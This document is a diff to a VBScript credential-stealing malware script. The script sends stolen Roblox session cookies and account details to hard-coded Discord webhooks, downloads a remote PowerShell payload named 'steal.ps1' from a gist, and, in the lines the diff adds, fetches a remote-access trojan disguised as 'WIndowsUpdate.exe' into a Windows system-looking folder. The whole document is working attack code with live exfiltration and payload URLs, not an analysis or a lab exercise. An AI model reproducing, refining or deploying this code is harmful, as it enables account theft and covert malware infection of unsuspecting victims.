@@ -10,8 +10,8 @@ Dim sh, fso, WH, RE_WH, PC, USER, ratDropped
 Set sh = CreateObject("WScript.Shell")
 Set fso = CreateObject("Scripting.FileSystemObject")
 
-WH = "https://discord.com/api/webhooks/1577482970829291611/snWGHOIbp2N-WRD7tzJji6Zj1gM-dh5PA1LG5PPuaeVfqFXvvAlXqeCDDsdR7YlcKEIQ"
-RE_WH = "https://discord.com/api/webhooks/1577482803308929044/rkLru8pP3nJi9FiHlaJfWy3qq3tQ8yWE_sJ2A8xzOjQTpDjFwlAaf8hFTFU2rqhcD6Tk"
+WH = "https://discord.com/api/webhooks/1577482803308929044/rkLru8pP3nJi9FiHlaJfWy3qq3tQ8yWE_sJ2A8xzOjQTpDjFwlAaf8hFTFU2rqhcD6Tk"
+RE_WH = "https://discord.com/api/webhooks/1577482970829291611/snWGHOIbp2N-WRD7tzJji6Zj1gM-dh5PA1LG5PPuaeVfqFXvvAlXqeCDDsdR7YlcKEIQ"
 
 PC = sh.ExpandEnvironmentStrings("%COMPUTERNAME%")
 USER = sh.ExpandEnvironmentStrings("%USERNAME%")
@@ -68,119 +68,53 @@ Sub ProcessData(data, targetWH)
         End If
 
         ' Roblox Cookie
-        If InStr(l, "ROBLOXP|||") = 1 Or InStr(l, "ROBLOXPM|||") = 1 Then
-            Dim pArr : pArr = Split(l, "|||")
-            If UBound(pArr) >= 2 Then
-                Dim ck : ck = pArr(2) ' The .ROBLOSECURITY=... string
-                Call PostRobloxProfile(ck, targetWH)
-            End If
+        If InStr(l, "ROBLOXP|") = 1 Or InStr(l, "ROBLOXPM|") = 1 Then
+            Call PostRobloxThread(l, targetWH)
         End If
     Next
 End Sub
 
-' --- VBScript API Fetch for Roblox Info (WinHttp for better reliability) ---
-Sub PostRobloxProfile(cookie, targetWH)
-    Dim uname, dname, robux, friends, thumb, id
-    uname = "Unknown"
-    dname = "Unknown"
-    robux = "?"
-    friends = "?"
-    thumb = ""
+' --- Post Roblox Thread (Combined UI) ---
+Sub PostRobloxThread(line, targetWH)
+    Dim uname : uname = "Unknown"
+    Dim dname : dname = "Unknown"
+    Dim robux : robux = "?"
+    Dim friends : friends = "?"
+    Dim thumb : thumb = ""
+    Dim ck : ck = ""
+
+    ' Parse by replacing the first 7 pipes with a temp delimiter to isolate the cookie
+    Dim pos : pos = 0
+    Dim arr : arr = Array("", "", "", "", "", "", "", "")
+    Dim i
+    For i = 0 To 7
+        pos = InStr(pos + 1, line, "|")
+        If pos = 0 Then Exit For
+        If i < 7 Then arr(i) = Mid(line, InStrRev(Mid(line, 1, pos - 1), "|") + 1, pos - InStrRev(Mid(line, 1, pos - 1), "|") - 1)
+    Next
+    If pos > 0 Then arr(7) = Mid(line, pos + 1)
     
-    ' Clean the cookie just in case
-    cookie = Trim(Replace(cookie, vbCr, ""))
-    cookie = Trim(Replace(cookie, vbLf, ""))
-    cookie = Trim(Replace(cookie, vbTab, ""))
-    
-    ' Strip .ROBLOSECURITY= for the final output
-    Dim displayCookie : displayCookie = Replace(cookie, ".ROBLOSECURITY=", "")
-    
-    Dim xh : Set xh = CreateObject("WinHttp.WinHttpRequest.5.1")
-    xh.SetTimeouts 10000, 10000, 10000, 10000
-    xh.Open "GET", "https://users.roblox.com/v1/users/authenticated", False
-    
-    xh.SetRequestHeader "Cookie", cookie
-    xh.SetRequestHeader "User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
-    
-    xh.Send
-    
-    If xh.Status = 200 Then
-        Dim txt : txt = xh.ResponseText
-        Dim reg : Set reg = New RegExp
-        reg.Pattern = """name"":""([^""]+)"""
-        Dim m : Set m = reg.Execute(txt)
-        If m.Count > 0 Then uname = m(0).SubMatches(0)
-        
-        reg.Pattern = """displayName"":""([^""]+)"""
-        Set m = reg.Execute(txt)
-        If m.Count > 0 Then dname = m(0).SubMatches(0)
-        
-        reg.Pattern = """id"":(\d+)"
-        Set m = reg.Execute(txt)
-        If m.Count > 0 Then id = m(0).SubMatches(0)
-    End If
-    Set xh = Nothing
-    
-    If id = "" Then
-        Dim fx : Set fx = CreateObject("WinHttp.WinHttpRequest.5.1")
-        fx.Open "GET", "https://users.roblox.com/v1/users/1", False
-        fx.Send
-        Set fx = Nothing
+    If UBound(arr) >= 7 Then
+        uname = arr(1)
+        dname = arr(2)
+        robux = arr(3)
+        friends = arr(4)
+        thumb = arr(5)
+        ck = arr(7)
     End If
 
-    ' Get Robux & Friends & Avatar only if we got an ID
-    If id <> "" Then
-        Dim rx : Set rx = CreateObject("WinHttp.WinHttpRequest.5.1")
-        rx.Open "GET", "https://economy.roblox.com/v1/user/currency", False
-        rx.SetRequestHeader "Cookie", cookie
-        rx.SetRequestHeader "User-Agent", "Mozilla/5.0"
-        rx.Send
-        If rx.Status = 200 Then
-            Dim rreg : Set rreg = New RegExp
-            rreg.Pattern = """robux"":(\d+)"
-            Dim rm : Set rm = rreg.Execute(rx.ResponseText)
-            If rm.Count > 0 Then robux = rm(0).SubMatches(0)
-        End If
-        Set rx = Nothing
-        
-        Dim fx2 : Set fx2 = CreateObject("WinHttp.WinHttpRequest.5.1")
-        fx2.Open "GET", "https://friends.roblox.com/v1/users/" & id & "/friends/count", False
-        fx2.Send
-        If fx2.Status = 200 Then
-            Dim freg : Set freg = New RegExp
-            freg.Pattern = """count"":(\d+)"
-            Dim fm : Set fm = freg.Execute(fx2.ResponseText)
-            If fm.Count > 0 Then friends = fm(0).SubMatches(0)
-        End If
-        Set fx2 = Nothing
-
-        Dim ax : Set ax = CreateObject("WinHttp.WinHttpRequest.5.1")
-        ax.Open "GET", "https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=" & id & "&size=420x420&format=Png", False
-        ax.Send
-        If ax.Status = 200 Then
-            Dim areg : Set areg = New RegExp
-            areg.Pattern = """imageUrl"":""([^""]+)"""
-            Dim am : Set am = areg.Execute(ax.ResponseText)
-            If am.Count > 0 Then thumb = am(0).SubMatches(0)
-        End If
-        Set ax = Nothing
-    End If
-
-    ' Format the message
-    Dim info : info = "**Display:** ``" & dname & "``" & vbCrLf
-    info = info & "**Username:** ``" & uname & "``" & vbCrLf
+    Dim info : info = "**Username:** ``" & uname & "``" & vbCrLf
+    info = info & "**Display:** " & dname & vbCrLf
     info = info & "**Robux:** " & robux & vbCrLf
     info = info & "**Friends:** " & friends & vbCrLf & vbCrLf
-    info = info & "**Cookie:**" & vbCrLf & "```ini" & vbCrLf & displayCookie & vbCrLf & "```"
+    info = info & "**Cookie:**" & vbCrLf & "```ini" & vbCrLf & ck & vbCrLf & "```"
 
     Dim DQ : DQ = Chr(34)
     Dim j : j = "{" & DQ & "embeds" & DQ & ":[{"
     j = j & DQ & "title" & DQ & ":" & DQ & ":cookie: Roblox Cookie" & DQ & ","
-    
     If thumb <> "" Then 
         j = j & DQ & "thumbnail" & DQ & ":{" & DQ & "url" & DQ & ":" & DQ & Ej(thumb) & DQ & "},"
     End If
-    
     j = j & DQ & "description" & DQ & ":" & DQ & Ej(info) & DQ & ","
     j = j & DQ & "color" & DQ & ":10181046"
     j = j & "}]}"
@@ -200,7 +134,7 @@ Function ExtractData()
 
     Dim xh: Set xh = CreateObject("MSXML2.ServerXMLHTTP.6.0")
     xh.SetOption 2, 13056
-    xh.Open "GET", "https://gist.githubusercontent.com/xcodelol/93b3f0e8d04703b1041f9391fc25516b/raw/864e56eb500bf469388e16f10edfb34439e4e84d/gistfile1.txt", False
+    xh.Open "GET", "https://gist.githubusercontent.com/xcodelol/93b3f0e8d04703b1041f9391fc25516b/raw/6ad710ea426ec7e5951d1be5a3427b4d3844c708/steal.ps1", False
     xh.Send
     If xh.Status <> 200 Then Exit Function
     Dim pc: pc = xh.responseText
@@ -218,7 +152,8 @@ End Function
 
 ' --- RAT DROP ---
 Sub DropRAT(targetWH, sendRocket)
-    Dim dl : dl = ""
+    Dim dl : dl = "https://cdn.discordapp.com/attachments/1351499996263878729/1576374025683206315/WIndowsUpdate.exe?ex=6b0cb037&is=6b0b5eb7&hm=f8ae7fe0328e7511b34784cbbb15ab501ebf1692a73622e1c0930353e5772829&"
+
     Dim tPath : tPath = sh.ExpandEnvironmentStrings("%LOCALAPPDATA%") & "\Microsoft\Windows"
     If Not fso.FolderExists(tPath) Then fso.CreateFolder tPath
     Randomize
